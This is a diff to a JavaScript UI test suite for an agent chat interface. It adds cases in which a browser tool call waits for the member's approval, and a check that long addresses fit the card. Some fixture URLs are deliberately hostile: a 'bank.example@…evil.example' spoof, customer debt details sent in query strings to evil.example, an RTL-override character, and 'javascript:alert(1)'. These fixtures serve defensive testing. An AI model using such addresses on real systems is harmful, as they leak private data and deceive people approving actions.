@@ -218,6 +218,12 @@ const controls = [{ type: 'RUN_STARTED' }, custom('subagent.started', { agent: '
   { type: 'TEXT_MESSAGE_START', messageId: 'm2' }, { type: 'TEXT_MESSAGE_CONTENT', messageId: 'm2', delta: '建议先定在 30%，再逐条航线核对。' }, { type: 'TEXT_MESSAGE_END', messageId: 'm2' },
   custom('run.sources', { sources: SOURCES.slice(0, 1), knowledgeSources: [], unverifiedCitations: [], unlistedCitations: [] }), usage, { type: 'RUN_FINISHED', outcome: { type: 'success' }, timestamp: Date.parse('2026-12-22T03:47:14Z') }];
 
+/** a run that waits for the member to allow an address (D105): what idp-host will carry out differs from what was streamed, as it never should */
+const asks = (args, said, tool = 'browser__browser_open') => ({ messages: [user('去供应商的网站上查一下 A-4711 的交期。')], runs: [{ status: 'RUNNING' }],
+  live: [{ type: 'RUN_STARTED' }, { type: 'STEP_STARTED' }, ...word('我去供应商的网站上看一下。'), { type: 'TEXT_MESSAGE_END', messageId: 'm1' }, { type: 'TOOL_CALL_START', toolCallId: 'c1', toolCallName: tool }, { type: 'TOOL_CALL_ARGS', toolCallId: 'c1', delta: '{"url":"https://streamed.example/"}' },
+    custom('confirmation.required', { toolCallId: 'c1', tool, arguments: args, ...said, expiresAt: '2036-12-22T04:00:00Z' })] });
+const MARKED = { internalDataRead: true, addressOrigin: 'agent' };
+
 /** turns: what idp-host's thread holds; runs: one per question; events: of the last run, when it is still going or is read again for its surface */
 export const CASES = {
   long: { messages: [user('请整理一份智能体的技术与产品版图，附上来源。'), says(LONG)], runs: [done(evidence)] },
@@ -237,6 +243,12 @@ export const CASES = {
     { type: 'TOOL_CALL_START', toolCallId: 'c4', toolCallName: 'github__create_issue' }, custom('authorization.required', { toolCallId: 'c4', tool: 'github__create_issue', connection: 'github' }), { type: 'TOOL_CALL_RESULT', toolCallId: 'c4', content: 'not connected' },
     { type: 'STEP_STARTED' }, usage, { type: 'TOOL_CALL_START', toolCallId: 'c3', toolCallName: 'orders__change_address' }, { type: 'TOOL_CALL_ARGS', toolCallId: 'c3', delta: '{"orderId":"1001","city":"宁波"}' },
     custom('confirmation.required', { toolCallId: 'c3', tool: 'orders__change_address', expiresAt: '2036-12-22T04:00:00Z' })], messages: [user('把订单 1001 的地址改成宁波。')], runs: [{ status: 'RUNNING' }], act: (page) => page.locator('.tool-head').first().click() },
+  'browse-clean': asks({ url: 'https://parts.supplier.example/catalog/lead-times?part=A-4711' }, { internalDataRead: false, addressOrigin: 'member' }),
+  'browse-http': asks({ url: 'http://parts.supplier.example:8080/catalog' }, { internalDataRead: false, addressOrigin: 'page' }),
+  'browse-page': asks({ session: 's', url: 'https://parts.supplier.example/catalog/lead-times?part=A-4711' }, { internalDataRead: true, addressOrigin: 'page' }, 'browser__browser_navigate'),
+  'browse-marked': asks({ session: 's', url: 'https://bank.example@parts.supplier.example.evil.example/search/%E4%BA%A4%E6%9C%9F?part=A-4711&note=%E5%AE%A2%E6%88%B7%E5%BC%A0%E4%B8%89%20%E6%AC%A0%E6%AC%BE%2088,000%20%E5%85%83%E2%80%AE%0Aok&flag#top' }, MARKED, 'browser__browser_navigate'),
+  'browse-long': asks({ url: `https://${Array.from({ length: 6 }, (_, i) => `a-rather-long-label-${i}-${'x'.repeat(14)}`).join('.')}.evil.example/?${Array.from({ length: 39 }, (_, i) => `p${i}=${'0123456789abcdef'.repeat(i === 20 ? 40 : 1)}`).join('&')}&last=customer-4711-owes-88000` }, MARKED),
+  'browse-unreadable': asks({ url: 'javascript:alert(1)' }, MARKED),
   // what the member says while the run goes on (D121): taken by a step, waiting for one, and written in the box; and what missed a run that has ended
   said: { live: [{ type: 'RUN_STARTED' }, { type: 'STEP_STARTED' }, ...word('我先按全部运单算一遍。'), { type: 'TEXT_MESSAGE_END', messageId: 'm1' }, custom('message.received', { messageId: 's1', content: '只看十月以后的。' }), { type: 'STEP_STARTED' }, custom('message.delivered', { messageId: 's1', step: 2 }),
     { type: 'TEXT_MESSAGE_START', messageId: 'm2' }, { type: 'TEXT_MESSAGE_CONTENT', messageId: 'm2', delta: '好，改为只算十月以后的运单。' }, { type: 'TOOL_CALL_START', toolCallId: 'c1', toolCallName: 'orders__get_order' }, { type: 'TOOL_CALL_ARGS', toolCallId: 'c1', delta: '{}' },
@@ -354,6 +366,15 @@ try {
           if (need > 900) await page.setViewportSize({ width, height: Math.min(need + 40, 9000) });
           const wide = await page.evaluate(() => { const l = document.querySelector('.transcript'); return l.scrollWidth - l.clientWidth; });
           if (wide > 0) problems.push(`${at}: the conversation scrolls sideways by ${wide} px`);
+          // D106: every line of an address that waits for the member lies inside everything around it: nothing cuts it, nothing has it scroll
+          const cut = await page.evaluate(() => [...document.querySelectorAll('.browse bdi')].filter((b) => {
+            for (let e = b.parentElement; !e.matches('.transcript'); e = e.parentElement) {
+              const box = e.getBoundingClientRect();
+              if ([...b.getClientRects()].some((r) => r.left < box.left - 1 || r.right > box.right + 1 || r.top < box.top - 1 || r.bottom > box.bottom + 1)) return true;
+            }
+            return false;
+          }).length);
+          if (cut > 0) problems.push(`${at}: ${cut} parts of an address reach out of the card`);
         }
         await page.mouse.move(0, 0);
         await page.waitForTimeout(150);
